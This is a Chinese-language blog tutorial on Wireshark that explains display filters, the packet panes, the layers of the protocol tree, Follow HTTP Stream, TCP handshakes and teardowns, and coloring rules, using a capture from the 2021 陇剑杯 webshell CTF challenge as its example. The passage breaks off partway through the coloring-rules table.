+<h3 id="2、使用方式-1"><a href="#2、使用方式-1" class="headerlink" title="2、使用方式"></a>2、使用方式</h3><p>直接在上方过滤栏输入语句，修改后立即生效。 提示：过滤栏自带语法校验，绿色正确、红色错误。</p>
+<blockquote>
+<p>补充注意：</p>
+<ol>
+<li>BPF 抓包过滤器 和 显示过滤器语法不能混用；</li>
+<li>显示过滤器支持协议内部字段，如 <code>http.request.method == &quot;GET&quot;</code>，CTF 流量分析经常用到；</li>
+<li>等号两侧建议保留空格，减少解析异常。</li>
+</ol>
+</blockquote>
+<h1 id="数据包含义"><a href="#数据包含义" class="headerlink" title="数据包含义"></a>数据包含义</h1><p>我们前面说了，界面最大的三个部分：</p>
+<ul>
+<li><strong>包列表（上）</strong>：序号、时间、源、目的、协议、长度、Info（Wireshark 自动分析提示，如重传、SYN）。</li>
+<li><strong>包详情（中）</strong>：树形展开协议栈：Frame → Ethernet → IPv4&#x2F;IPv6 → TCP&#x2F;UDP → 应用层，每个字段都可以右键作为过滤条件。</li>
+<li><strong>字节面板（下）</strong>：原始十六进制 + ASCII，CTF 中的提取隐藏数据经常看此处。</li>
+</ul>
+<h2 id="陇剑杯-2021"><a href="#陇剑杯-2021" class="headerlink" title="陇剑杯 2021"></a>陇剑杯 2021</h2><p>以 NSSCTF(MISC) — [陇剑杯 2021] webshell 这道 Wireshark 题目为例，我们分析一下这些数据包的含义：</p>
+<img src="/img/shark05.png">
+
+<ul>
+<li>首先流量包里面混杂了大量 HTTP 资源加载：<code>jquery.js</code>、css、html，是网站正常页面加载流程（后面才会出现攻击者上传木马、POST、socks5 的流量）。</li>
+<li>源 IP、目的 IP 都是 <code>192.168.2.197</code>，并且帧详情写了 <code>Null/Loopback</code>。所以大概率出题者是在同一台机器上搭建环境抓包（Web 服务、攻击行为都跑在这一台主机）。</li>
+<li>既然说到这里了，那就再<strong>提提计网的基础：</strong></li>
+</ul>
+<h2 id="计网基础"><a href="#计网基础" class="headerlink" title="计网基础"></a>计网基础</h2><blockquote>
+<p>OSI 七层及一些端口：<a target="_blank" rel="noopener" href="https://chocoteaaa.github.io/net/">盘点那些我一直没搞清楚的计网、内网、网工相关的东西 | choco</a></p>
+</blockquote>
+<h3 id="1、HTTP-之前要有-TCP-连接"><a href="#1、HTTP-之前要有-TCP-连接" class="headerlink" title="1、HTTP 之前要有 TCP 连接"></a>1、HTTP 之前要有 TCP 连接</h3><p>HTTP&#x2F;1.1（图里是 HTTP&#x2F;1.1）属于<strong>应用层协议</strong>，它本身没有保证可靠传输、排序、重传的能力，它是架在 TCP 之上的。 所以规则是： 在发送 HTTP 请求报文（GET、POST 这些）之前，客户端和 Web 服务器要先完成 <strong>TCP 三次握手</strong>。三次握手的目的不是 “测试能不能 ping 通”，它要完成这几件事：</p>
+<ul>
+<li>双方互相告知自己的初始序列号，用来给后续数据分段编号；</li>
+<li>协商 TCP 的窗口大小、MSS、选项（图中能看到 <code>Win</code>、TSval 这类 TCP 选项）；</li>
+<li>确认双方收发功能正常，建立一条可靠的双向字节流通道。</li>
+</ul>
+<p>握手成功之后，才会在这个 TCP 流里面传送 HTTP 请求、HTTP 响应。 HTTP 包只是这个 TCP 通道里承载的数据。 后续传输结束之后，还会用 FIN、RST 来关闭这条 TCP 连接。</p>
+<blockquote>
+<p>补充：HTTP&#x2F;1.1 默认支持长连接（keep-alive），一次握手建立的 TCP 连接，可以连续传多个 HTTP 请求，不是发一次 GET 就断开一次。图中连续一堆 js、css、html 的 GET，就是复用同一条 TCP 连接。</p>
+</blockquote>
+<h3 id="2、选中端口中的：-8081-→-58201-那个是服务端？"><a href="#2、选中端口中的：-8081-→-58201-那个是服务端？" class="headerlink" title="2、选中端口中的： 8081 →  58201 那个是服务端？"></a>2、选中端口中的： 8081 →  58201 那个是服务端？</h3><p>包写的：<code>Src Port: 8081，Dst Port: 58201</code>，TCP。则是否：本机 IP 的 8081 <strong>访问</strong> 58201 服务端口？</p>
+<ul>
+<li><strong>源端口 &#x3D; 发送方端口，目的端口 &#x3D; 接收方端口</strong></li>
+<li>这条包：是从 <code>8081</code> 发往 <code>58201</code>。也就是：<strong>8081 这个程序在发送数据，发给本机 58201 端口监听的程序</strong>。</li>
+</ul>
+<p>很多人会下意识将此处理解成：“58201 是服务，别人访问 58201”。这个要看 TCP 会话的发起方向：</p>
+<ul>
+<li>通常 Web 服务监听 <code>8081</code>（服务端）；客户端会随机开高位端口（这里 58201 就是客户端临时端口）去连接 8081；</li>
+<li>三次握手完成之后，来回两个方向的包都会存在：<ul>
+<li>客户端 → 服务端：src&#x3D;58201，dst&#x3D;8081（请求包）</li>
+<li>服务端 → 客户端：src&#x3D;8081，dst&#x3D;58201（响应包，就是你选中的这条）</li>
+</ul>
+</li>
+</ul>
+<p>所以反了： 这条包不是 “8081 访问 58201 服务”，而是 <strong>Web 服务（8081）回复本机上客户端（58201）的回包</strong>。</p>
+<h3 id="3、端口现象：高位端口-58201-→-8081"><a href="#3、端口现象：高位端口-58201-→-8081" class="headerlink" title="3、端口现象：高位端口 58201 → 8081"></a>3、端口现象：高位端口 58201 → 8081</h3><blockquote>
+<p>在上面连接的文章的端口相关处，我们讲了每一条 TCP 连接都会使用操作系统分配的随机高位端口，访问固定<strong>服务器 IP + (默认)服务端口</strong>，此处同理：</p>
+</blockquote>
+<ul>
+<li><code>8081</code>：服务端监听端口，Web 服务在这里被动等着别人连它；</li>
+<li><code>58201</code>：客户端的<strong>临时源端口（动态端口 &#x2F; 私有端口）</strong>，操作系统随机分配的高位端口。</li>
+</ul>
+<p>一条正常 Web 会话的发起顺序：</p>
+<ol>
+<li>客户端程序（浏览器、攻击脚本）向系统申请一个随机高位端口，作为自己这边的出口；</li>
+<li>发起 TCP SYN：<code>src:58201 → dst:8081</code>；</li>
+<li>握手完成；</li>
+<li>客户端从 <code>58201</code> 发出 HTTP GET&#x2F;POST 请求到 <code>8081</code>；</li>
+<li>服务器回复：<code>src:8081 → dst:58201</code>（就是你选中的第 14 条这种回包）。</li>
+</ol>
+<p>你看到所有 HTTP 流量都是：高位端口访问固定 8081，说明两件核心事情：</p>
+<ul>
+<li><strong>8081 是服务端，提供 Web 服务</strong>，它固定监听这个端口，不主动发起 Web 访问；</li>
+<li>发起 HTTP 请求的一方（客户端），每一条 TCP 连接都会使用操作系统分配的随机高位端口。 如果新开一条连接，端口可能变成 58202、58209 等；长连接复用的时候，这条会话就一直沿用同一个客户端端口。</li>
+</ul>
+<h2 id="树形展开协议栈"><a href="#树形展开协议栈" class="headerlink" title="树形展开协议栈"></a>树形展开协议栈</h2><p>按照 TCP 包图片中的内容：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">Frame 14: 16388 bytes on wire (131104 bits), 16388 bytes captured (131104 bits)</span><br><span class="line">Null/Loopback</span><br><span class="line">Internet Protocol Version 4, Src: 192.168.2.197, Dst: 192.168.2.197</span><br><span class="line">Transmission Control Protocol, Src Port: 8081, Dst Port: 58201, Seq: 19516, Ack: 1136, Len: 16332</span><br></pre></td></tr></table></figure>
+
+<h3 id="第一层：Frame（帧记录，不是网络协议）"><a href="#第一层：Frame（帧记录，不是网络协议）" class="headerlink" title="第一层：Frame（帧记录，不是网络协议）"></a>第一层：Frame（帧记录，不是网络协议）</h3><p><code>Frame 14</code>：这是 Wireshark 给这条包分配的序号，就是列表里的第 14 号包。</p>
+<ul>
+<li><strong>bytes on wire</strong>：这条包在传输线路上原本的总长度。如果抓包时没有截断，它代表报文本来的大小；如果网卡 snaplen 限制截断包，这个值仍然是原始真实长度。</li>
+<li><strong>bytes captured</strong>：Wireshark 实际读到、保存进 pcap 文件里的字节。如果设置了抓包截断，这个值会比 <code>on wire</code> 更小；你这里两者相等，代表完整抓到了整条包。</li>
+<li>Frame 里面还隐藏着捕获时间戳、捕获接口信息，展开后能看到。</li>
+</ul>
+<h3 id="第二层：Null-Loopback"><a href="#第二层：Null-Loopback" class="headerlink" title="第二层：Null&#x2F;Loopback"></a>第二层：Null&#x2F;Loopback</h3><p>正常有线网卡一般是 <code>Ethernet II</code>（以太网头，带 MAC）。 这里是 <code>Null/Loopback</code>，是本机回环捕获的链路层伪头部：流量根本没有走网线、没有经过交换机，是操作系统内核直接转发给本机另一个进程。</p>
+<blockquote>
+<p>这印证了我们前面说的：靶场是单机环境，客户端和 web 服务都跑在同一台机器上。</p>
+</blockquote>
+<h3 id="第三层：Internet-Protocol-Version-4（IPv4-网络层）"><a href="#第三层：Internet-Protocol-Version-4（IPv4-网络层）" class="headerlink" title="第三层：Internet Protocol Version 4（IPv4 网络层）"></a>第三层：Internet Protocol Version 4（IPv4 网络层）</h3><ul>
+<li><code>Src</code>：IP 报文源地址；<code>Dst</code>：IP 报文目的地址。这里两者一样，本机内部转发。</li>
+<li>展开之后可以看到：<code>TTL</code>、<code>协议号</code>（这里协议号代表上层是 TCP）、是否分片、IP 头部校验和。</li>
+<li>安全分析时，靠这一层定位通信双方；应急的时候看 TTL 还能辅助判断操作系统。</li>
+</ul>
+<h3 id="第四层：Transmission-Control-Protocol（TCP-传输层）"><a href="#第四层：Transmission-Control-Protocol（TCP-传输层）" class="headerlink" title="第四层：Transmission Control Protocol（TCP 传输层）"></a>第四层：Transmission Control Protocol（TCP 传输层）</h3><ul>
+<li><code>Src Port: 8081</code>：发送方端口（这条包是 web 服务向外发回响应）</li>
+<li><code>Dst Port: 58201</code>：接收方端口（客户端临时高位端口）</li>
+<li><code>Seq（Sequence number，序列号）</code>：TCP 的字节流编号。TCP 把所有数据看成一串连续字节，序列号标记当前发送数据的起始位置，用来保证有序、去重。</li>
+<li><code>Ack（Acknowledgment number，确认号）</code>：接收方告诉对方：到这个序号之前的数据我全部收到了，你接下来发这个序号之后的数据。</li>
+<li><code>Len</code>：TCP 载荷长度（不包含 TCP 头部），也就是上层交给 TCP 的数据量。</li>
+<li>你截图里还能看到 <code>Win</code>（窗口大小，流量控制，对方最多能收多少字节）、<code>TSval</code> 时间戳选项，用来计算往返时延 RTT。</li>
+<li>还有 TCP 标志位（这条包是 ACK）：SYN、ACK、PSH、FIN、RST 这些，三次握手、异常断开、数据推送都靠标志识别。</li>
+</ul>
+<h3 id="最下方十六进制面板（Packet-Bytes）"><a href="#最下方十六进制面板（Packet-Bytes）" class="headerlink" title="最下方十六进制面板（Packet Bytes）"></a>最下方十六进制面板（Packet Bytes）</h3><p>三列：</p>
+<ol>
+<li>最左边：偏移（offset，十六进制，代表这一行数据距离报文开头多少字节）</li>
+<li>中间：原始十六进制字节</li>
+<li>右侧：转换成 ASCII 字符；不可打印字符显示成 <code>.</code>。 CTF 经常在这里直接找明文密码、shell 内容，当协议解析没能自动识别的时候，原始字节就是兜底证据。</li>
+</ol>
+<h2 id="若为-HTTP-环境下的协议栈："><a href="#若为-HTTP-环境下的协议栈：" class="headerlink" title="若为 HTTP 环境下的协议栈："></a>若为 HTTP 环境下的协议栈：</h2><p>除了上述四个 TCP 常见的类型，还会多出如下几行：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">[3 Reassembled TCP Segments (19389 bytes): #89(16332), #90(3052), #91(5)]  # 示例</span><br><span class="line">Hypertext Transfer Protocol</span><br><span class="line">Line-based text data: text/css (12 lines)</span><br></pre></td></tr></table></figure>
+
+
+
+<h3 id="一、-Reassembled-TCP-Segments"><a href="#一、-Reassembled-TCP-Segments" class="headerlink" title="一、[Reassembled TCP Segments]"></a>一、[Reassembled TCP Segments]</h3><p>Wireshark 的重组提示。一个完整 HTTP 消息太大，被切成多个 TCP 分段；Wireshark 把它们拼起来，交给 HTTP 解析。括号里是参与重组的包编号。这个是分析 POST 提交、木马 payload 很常用的点。<a target="_blank" rel="noopener" href="https://www.wireshark.org/docs/wsug_html_chunked/ChAdvReassemblySection?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiIwYzJmYjNiOWMyOGM1MWZiLTQxNDdmNWZlYWU0MTY0ZDcifQ==">Wireshark</a></p>
+<blockquote>
+<p><strong>带此参数的包一般跟在 TCP 后，如图：</strong></p>
+</blockquote>
+<img src="/img/shark06.png">
+
+
+
+<h3 id="二、Hypertext-Transfer-Protocol"><a href="#二、Hypertext-Transfer-Protocol" class="headerlink" title="二、Hypertext Transfer Protocol"></a>二、Hypertext Transfer Protocol</h3><p>这是 Wireshark 的协议树分支标题：代表这一段 payload 被识别为 HTTP 协议层。 前面已经有链路层（Null&#x2F;Loopback）、IP 层、TCP 层；TCP 把数据交付给上层，上层协议就是 HTTP，所以这里展开 HTTP 的解析内容。 只要包里面承载了 HTTP 报文，就会出现这一行。</p>
+<h3 id="三（二-一）、HTTP-消息体（body）的载荷解析常见结果"><a href="#三（二-一）、HTTP-消息体（body）的载荷解析常见结果" class="headerlink" title="三（二.一）、HTTP 消息体（body）的载荷解析常见结果"></a>三（二.一）、HTTP 消息体（body）的载荷解析常见结果</h3><p><strong>Hypertext Transfer Protocol（HTTP）是这一组的主应用层协议</strong>。 后面这些(JSON、css、表单编码)不是独立协议，是 HTTP 消息体（body）的载荷解析结果，由 Wireshark 根据 <code>Content-Type</code> 自动识别展开。</p>
+<blockquote>
+<p>再试一遍，<strong>都是解析结果</strong>。</p>
+</blockquote>
+<ul>
+<li><strong>Media Type</strong><ul>
+<li>归属：HTTP 头部里的信息，对应 HTTP 头 <code>Content-Type</code></li>
+<li>位置：<code>Hypertext Transfer Protocol</code> 节点内部，和请求行 &#x2F; 状态行、其他 HTTP 头并列</li>
+<li>作用：标记报文主体的数据类型，是 Wireshark 识别解析 body 的依据</li>
+</ul>
+</li>
+<li><strong>has N chunks (including last chunk)</strong><ul>
+<li>归属：HTTP 的传输机制提示（分块传输）</li>
+<li>位置：<code>Hypertext Transfer Protocol</code> 一级节点下</li>
+<li>触发条件：报文头存在 <code>Transfer-Encoding: chunked</code>，不使用固定 <code>Content-Length</code>，数据分块传输</li>
+</ul>
+</li>
+<li><strong>JavaScript Object Notation: application&#x2F;json</strong><ul>
+<li>归属：HTTP 消息体载荷子解析结果</li>
+<li>位置：<code>Hypertext Transfer Protocol</code> 下方，头部 <code>Content-Type: application/json</code> 时出现</li>
+<li>场景：接口返回的是 JSON 数据</li>
+</ul>
+</li>
+<li><strong>Line-based text data: text&#x2F;css（同类还有 text&#x2F;html、text&#x2F;javascript）</strong><ul>
+<li>归属：HTTP 消息体载荷子解析结果</li>
+<li>位置：<code>Hypertext Transfer Protocol</code> 下方，头部 <code>Content-Type</code> 为对应文本类型时出现</li>
+<li>场景：网页静态资源文本</li>
+</ul>
+</li>
+<li><strong>HTML Form URL Encoded: application&#x2F;x-www-form-urlencoded（POST 就这个）</strong><ul>
+<li>归属：HTTP 消息体载荷子解析结果</li>
+<li>位置：<code>Hypertext Transfer Protocol</code> 下方，POST 请求、<code>Content-Type: application/x-www-form-urlencoded</code> 时出现</li>
+<li>场景：网页表单提交（CTF 经常在这里找账号密码）</li>
+</ul>
+</li>
+</ul>
+<h3 id="总结"><a href="#总结" class="headerlink" title="总结"></a>总结</h3><ul>
+<li>Wireshark 详情面板<strong>固定层级顺序</strong>（从上至下）<ul>
+<li><code>Frame</code>：捕获统计信息，不属于网络协议栈</li>
+<li>链路层：<code>Null/Loopback</code> 或 <code>Ethernet II</code></li>
+<li>网络层：<code>Internet Protocol Version 4（IPv4）</code></li>
+<li>传输层：<code>Transmission Control Protocol（TCP）</code></li>
+<li><code>Hypertext Transfer Protocol</code>（主应用层）：包含请求 &#x2F; 响应行、HTTP 头（Media Type）、chunks 提示、消息体载荷</li>
+</ul>
+</li>
+<li><strong>区分两类提示</strong><ul>
+<li>不带方括号：<code>Media Type</code>、JSON、表单、Line-based text data：协议本身内容解析</li>
+<li>带 <code>[xxx]</code>：<code>[Reassembled TCP Segments]</code> 等：Wireshark 额外的辅助分析注释</li>
+</ul>
+</li>
+</ul>
+<h2 id="猪猪-HTTP-流："><a href="#猪猪-HTTP-流：" class="headerlink" title="猪猪 HTTP 流："></a>猪猪 HTTP 流：</h2><h3 id="一、追踪-HTTP-流（Follow-HTTP-Stream）是什么"><a href="#一、追踪-HTTP-流（Follow-HTTP-Stream）是什么" class="headerlink" title="一、追踪 HTTP 流（Follow HTTP Stream）是什么"></a>一、追踪 HTTP 流（Follow HTTP Stream）是什么</h3><p>普通包列表是按 “单个帧” 拆分展示：一条 HTTP 请求 &#x2F; 响应可能被拆进好几个 TCP 分段，还有分块传输、重组，一个个点开看很碎。 <strong>追踪 HTTP 流 &#x3D; Wireshark 按照 HTTP 协议语义，把同一条 HTTP 会话里请求、响应重组、整理成完整文本对话</strong>，不是单纯拼原始 TCP 字节；它会自动处理 chunked 分块、重组，把 HTTP 头 + body 一起整理出来，适合 CTF 找密码、日志路径、webshell 载荷。</p>
+<p>区分易混点：</p>
+<ul>
+<li>追踪 TCP 流：拼底层 TCP 原始字节，还会保留传输层外壳；</li>
+<li>追踪 HTTP 流：交给 HTTP 解析器处理之后再展示，更贴合 Web 业务。</li>
+<li>如果选中的包不是 HTTP，这个选项会灰色不可点<a target="_blank" rel="noopener" href="https://www.wireshark.org/docs/wsug_html/?f_link_type=f_linkinlinenote&flow_extra=eyJpbmxpbmVfZGlzcGxheV9wb3NpdGlvbiI6MCwiZG9jX3Bvc2l0aW9uIjowLCJkb2NfaWQiOiJiM2ExNmMyMjFmNTEyNTI2LTQ3MTk2NTM2MWIwYWMzNTgifQ==">Wireshark</a>。</li>
+</ul>
+<h3 id="二、标准操作路径（三条任选其一）"><a href="#二、标准操作路径（三条任选其一）" class="headerlink" title="二、标准操作路径（三条任选其一）"></a>二、标准操作路径（三条任选其一）</h3><p>前提：包列表里选中<strong>属于这条 HTTP 会话里任意一个 HTTP 包</strong>（GET、POST、200 响应包都可以）。</p>
+<ol>
+<li>右键该数据包 →【追踪】→【HTTP 流】（中文界面）</li>
+<li>顶部菜单栏：【分析（Analyze）】→【追踪】→【HTTP 流】</li>
+<li>快捷键方式没有统一固定快捷键，优先上面两种。</li>
+</ol>
+<p>打开之后，Wireshark 会自动两件事：</p>
+<ul>
+<li>在上方显示过滤器自动填入这条流对应的过滤（例如 <code>http.stream eq x</code>），列表只保留这条会话相关包；</li>
+<li>弹出独立的 “HTTP 流” 窗口。</li>
+</ul>
+<h3 id="三、弹窗界面说明（重点）"><a href="#三、弹窗界面说明（重点）" class="headerlink" title="三、弹窗界面说明（重点）"></a>三、弹窗界面说明（重点）</h3><ol>
+<li><strong>颜色区分方向（默认）</strong><ul>
+<li>客户端发出（请求：GET &#x2F; POST、表单、payload）：<strong>一种颜色，一般为红色，在上面</strong></li>
+<li>服务端返回（响应：页面内容、phpinfo、执行结果、日志内容）：<strong>另一种颜色，蓝色，下面</strong></li>
+</ul>
+</li>
+<li>下拉选择格式：<ul>
+<li><code>ASCII</code>：最常用，看明文、账号密码、路径、日志内容（CTF 首选）</li>
+<li>还有 Hex、Raw、UTF‑8 等，遇到中文乱码时切换</li>
+</ul>
+</li>
+<li>按钮：<ul>
+<li><code>保存为(Save as)</code>：把重组后的完整 HTTP 对话导出文本，方便搜索；</li>
+<li><code>打印</code>：输出；</li>
+<li><code>Back / 关闭窗口</code>：关闭弹窗；注意：部分版本点 Back 会清空刚才自动设置的流过滤器。</li>
+</ul>
+</li>
+<li>内容顺序：从上往下就是真实交互顺序：客户端请求 → 服务器响应。</li>
+</ol>
+<h3 id="四、原理补充总结"><a href="#四、原理补充总结" class="headerlink" title="四、原理补充总结"></a>四、原理补充总结</h3><ol>
+<li>它绑定的是<strong>一次 HTTP 会话</strong>，不是单个包；只要属于同一个 HTTP 流，分散在多个 TCP 分段里的 body 会被合并；<code>Transfer-Encoding: chunked</code> 的分块会被解析、去掉 chunk 长度标记，直接展示最终 body。</li>
+<li>它不等于重新抓包，只是对已经抓到的流量做解析重组；原始 pcap 文件本身不会被修改。</li>
+<li>只对明文 HTTP 有效；HTTPS 包这里看不到明文，需要 TLS 密钥。</li>
+</ol>
+<hr>
+<h1 id="TCP-34（带序号、标志、参数变化）"><a href="#TCP-34（带序号、标志、参数变化）" class="headerlink" title="TCP 34（带序号、标志、参数变化）"></a>TCP 34（带序号、标志、参数变化）</h1><h2 id="TCP-三次握手-四次挥手"><a href="#TCP-三次握手-四次挥手" class="headerlink" title="TCP 三次握手 + 四次挥手"></a>TCP 三次握手 + 四次挥手</h2><p>先记住前提：TCP 是面向连接、可靠的字节流，连接是双向的（A→B、B→A 两条独立数据流）。 标志位（在 Wireshark TCP 详情里会看到）：</p>
+<table>
+<thead>
+<tr>
+<th align="left">标记</th>
+<th align="left">全称</th>
+<th align="left">作用</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">SYN</td>
+<td align="left">Synchronize</td>
+<td align="left">同步，协商初始序列号，用来发起连接</td>
+</tr>
+<tr>
+<td align="left">ACK</td>
+<td align="left">Acknowledge</td>
+<td align="left">确认有效，确认号字段才有意义</td>
+</tr>
+<tr>
+<td align="left">FIN</td>
+<td align="left">Finish</td>
+<td align="left">结束，本方不再发送数据，请求关闭方向上的流</td>
+</tr>
+<tr>
+<td align="left">PSH</td>
+<td align="left">Push</td>
+<td align="left">尽快把数据交给上层应用（POST、网页数据经常带）</td>
+</tr>
+<tr>
+<td align="left">RST</td>
+<td align="left">Reset</td>
+<td align="left">强制断开连接</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>两个核心参数：</p>
+<ul>
+<li><strong>Seq（Sequence Number，序列号）</strong>：标识自己发送数据的字节编号。</li>
+<li><strong>Ack（Acknowledgment Number，确认号）</strong>：我收到了你到 <code>Ack-1</code> 的全部字节，下一次我期待收到 <code>Ack</code>。 注意：SYN、FIN 本身也要占用一个序号，就算不带数据载荷，Seq 也会 +1。</li>
+</ul>
+</blockquote>
+<h2 id="三次握手-——-建立连接"><a href="#三次握手-——-建立连接" class="headerlink" title="三次握手 —— 建立连接"></a>三次握手 —— 建立连接</h2><p>角色约定：</p>
+<ul>
+<li>客户端（此处随机高位端口，比如 58201）</li>
+<li>服务端（8081，web 服务）</li>
+</ul>
+<h3 id="第-1-包：客户端-→-服务端-【SYN】"><a href="#第-1-包：客户端-→-服务端-【SYN】" class="headerlink" title="第 1 包：客户端 → 服务端 【SYN】"></a>第 1 包：客户端 → 服务端 【SYN】</h3><ul>
+<li><code>SYN = 1，ACK = 0</code></li>
+<li>客户端选一个随机初始序列号：<code>ISN_C</code>（Initial Sequence Number Client）</li>
+<li><code>Seq = ISN_C</code></li>
+<li>Ack 无意义（ACK 标志为 0）</li>
+<li>含义：我想和你建立连接，我的起始字节编号是 <code>ISN_C</code>。</li>
+</ul>
+<h3 id="第-2-包：服务端-→-客户端-【SYN-ACK】"><a href="#第-2-包：服务端-→-客户端-【SYN-ACK】" class="headerlink" title="第 2 包：服务端 → 客户端 【SYN + ACK】"></a>第 2 包：服务端 → 客户端 【SYN + ACK】</h3><ul>
+<li><code>SYN = 1，ACK = 1</code></li>
+<li><code>Seq = ISN_S</code>：服务端自己的随机初始序列号</li>
+<li><code>Ack = ISN_C + 1</code>：确认客户端的 SYN（SYN 占 1 个序号）</li>
+<li>含义：收到你的连接请求；我也同意建立连接，我的起始编号是 <code>ISN_S</code>。</li>
+</ul>
+<h3 id="第-3-包：客户端-→-服务端-【ACK】"><a href="#第-3-包：客户端-→-服务端-【ACK】" class="headerlink" title="第 3 包：客户端 → 服务端 【ACK】"></a>第 3 包：客户端 → 服务端 【ACK】</h3><ul>
+<li><code>SYN = 0，ACK = 1</code></li>
+<li><code>Seq = ISN_C + 1</code></li>
+<li><code>Ack = ISN_S + 1</code>：确认服务端的 SYN</li>
+<li>这一包可以带应用数据（HTTP 请求），也可以只纯 ACK 不带载荷。</li>
+</ul>
+<p>三次握手结束：双向序号同步完成，连接就绪，可以传输 HTTP 数据。</p>
+<blockquote>
+<p>结合图中的现象： 在任意一条 HTTP GET 之前，一定先有这 3 个包；HTTP&#x2F;1.1 keep‑alive 复用连接时，后面的 GET 不再重新握手。</p>
+</blockquote>
+<h2 id="数据传输阶段（穿插在这里）"><a href="#数据传输阶段（穿插在这里）" class="headerlink" title="数据传输阶段（穿插在这里）"></a>数据传输阶段（穿插在这里）</h2><p>握手之后，正常发包规则： </p>
+<ul>
+<li>客户端发一段长度为 <code>L</code> 的数据： </li>
+<li><code>Seq = x</code>，对方回复 <code>Ack = x + L</code>。 </li>
+<li>如果是服务端返回 css、js（就是你选中的 <code>200 OK</code> 包）：服务端 <code>Seq = m</code>，客户端回复 <code>Ack = m + L</code>。 </li>
+<li><code>Win</code>（窗口大小）在这里做流量控制：告诉对方我现在最多能接收多少字节，防止发送方发太快撑爆接收缓冲区。</li>
+</ul>
+<h2 id="四次挥手-——-关闭连接"><a href="#四次挥手-——-关闭连接" class="headerlink" title="四次挥手 —— 关闭连接"></a>四次挥手 —— 关闭连接</h2><p>因为 TCP 是<strong>全双工</strong>，两个方向可以独立关闭：A 不再发数据 ≠ B 不能继续发给 A。</p>
+<h3 id="第-1-包：主动关闭方-→-另一方-【FIN-ACK】"><a href="#第-1-包：主动关闭方-→-另一方-【FIN-ACK】" class="headerlink" title="第 1 包：主动关闭方 → 另一方 【FIN + ACK】"></a>第 1 包：主动关闭方 → 另一方 【FIN + ACK】</h3><p><code>FIN=1，ACK=1</code> <code>Seq = s</code>，<code>Ack</code> 是之前正常的确认号。 含义：我这边没有更多数据要发给你了。</p>
+<h3 id="第-2-包：对方回复-【ACK】"><a href="#第-2-包：对方回复-【ACK】" class="headerlink" title="第 2 包：对方回复 【ACK】"></a>第 2 包：对方回复 【ACK】</h3><p><code>ACK=1</code> <code>Ack = s + 1</code>，确认这条 FIN。 这一步只是确认关闭请求，<strong>另一方还可以继续发送剩下的数据</strong>。</p>
+<h3 id="第-3-包：对方发完剩余数据之后，发送-【FIN-ACK】"><a href="#第-3-包：对方发完剩余数据之后，发送-【FIN-ACK】" class="headerlink" title="第 3 包：对方发完剩余数据之后，发送 【FIN + ACK】"></a>第 3 包：对方发完剩余数据之后，发送 【FIN + ACK】</h3><p><code>FIN=1，ACK=1</code> 代表：我这边的数据也发送完毕，我也要关闭我这个方向的流。</p>
+<h3 id="第-4-包：发起关闭的一方回复-【ACK】"><a href="#第-4-包：发起关闭的一方回复-【ACK】" class="headerlink" title="第 4 包：发起关闭的一方回复 【ACK】"></a>第 4 包：发起关闭的一方回复 【ACK】</h3><p><code>ACK=1</code> <code>Ack = 对方Seq + 1</code> 连接正式释放。</p>
+<blockquote>
+<p>补充 TIME‑WAIT：主动关闭方发完最后这个 ACK 后，会进入 TIME‑WAIT 状态，等待 2MSL。目的：防止最后一条 ACK 丢包，对方重传 FIN。Wireshark 分析异常连接、半开连接的时候经常要看这个状态。</p>
+</blockquote>
+<h2 id="细节"><a href="#细节" class="headerlink" title="细节"></a>细节</h2><ol>
+<li>不是一定严格看到 4 个包：如果服务端在回复 ACK 的同时，本身已经没有数据要发送，可以把第二步 ACK 和第三步 FIN 合并，变成<strong>三次挥手</strong>。</li>
+<li><code>RST</code> 不是正常挥手：RST 是粗暴断开，不等待确认，一般程序崩溃、端口没监听、异常攻击触发。</li>
+<li>序列号在 Wireshark 默认显示的是相对序号（相对初始 ISN 的偏移），不是原始 ISN；可以右键 TCP 取消 “Relative Sequence Numbers” 看原始值。</li>
+<li>区分：SYN&#x2F;FIN 占序号，纯 ACK 包（不带数据）不消耗序号。像图中大量单独的 <code>[ACK]</code> 包，就是纯确认，Seq 不会往前走。</li>
+</ol>
+<h3 id="快速对照"><a href="#快速对照" class="headerlink" title="快速对照"></a>快速对照</h3><ul>
+<li>三次握手：同步双方初始序号，开通双向通道；SYN 用来同步。</li>
+<li>四次挥手：双向独立关闭；FIN 代表本方向数据流结束。</li>
+<li><code>Seq</code>：我发送字节的编号；<code>Ack</code>：我期待收到的下一个编号；<code>Win</code>：我还能接收多少。</li>
+</ul>
+<hr>
+<h1 id="数据包着色"><a href="#数据包着色" class="headerlink" title="数据包着色"></a>数据包着色</h1><p><strong>颜色是「着色规则」匹配出来的，规则可以自定义，匹配顺序从上往下，命中第一条就生效，不是固定死标准；你看到选中的蓝色底色，是选中高亮，不是协议颜色。</strong> 入口：顶部菜单 <code>View → Coloring Rules</code>，可以查看本机当前全部规则。</p>
+<p>下面是 Wireshark 默认着色规则里最常见的配色，这道 CTF 里只有 HTTP：</p>
+<table>
+<thead>
+<tr>
+<th align="left">底色</th>
+<th align="left">含义</th>
+<th align="left">详细说明（适合流量分析 &#x2F; CTF）</th>
+</tr>
+</thead>
+<tbody><tr>
+<td align="left">浅绿色（如图 GET &#x2F; HTTP 200）</td>
+<td align="left">HTTP</td>
+<td align="left">HTTP 请求、响应，网页、静态资源、POST 提交都容易是这个颜色；这也是你这道题找攻击行为重点观察的颜色。</td>
+</tr>
+<tr>
+<td align="left">浅紫色 &#x2F; 淡紫</td>
+<td align="left">普通 TCP（非特殊标记）</td>
+<td align="left">单纯 TCP 数据、普通 ACK，没有触发错误或特殊标志；像你截图里单独的 <code>[ACK]</code> 包很多是这一类。</td>
+</tr>
+<tr>
+<td align="left">淡蓝色</td>
+<td align="left">UDP</td>
+<td align="left">DNS、SNMP 这类 UDP 流量；CTF 里 DNS 隧道经常是这个颜色。</td>
+</tr>
+<tr>
+<td align="left">偏浅绿另一款（部分版本）</td>
+<td align="left">TCP 控制包 SYN &#x2F; FIN</td>
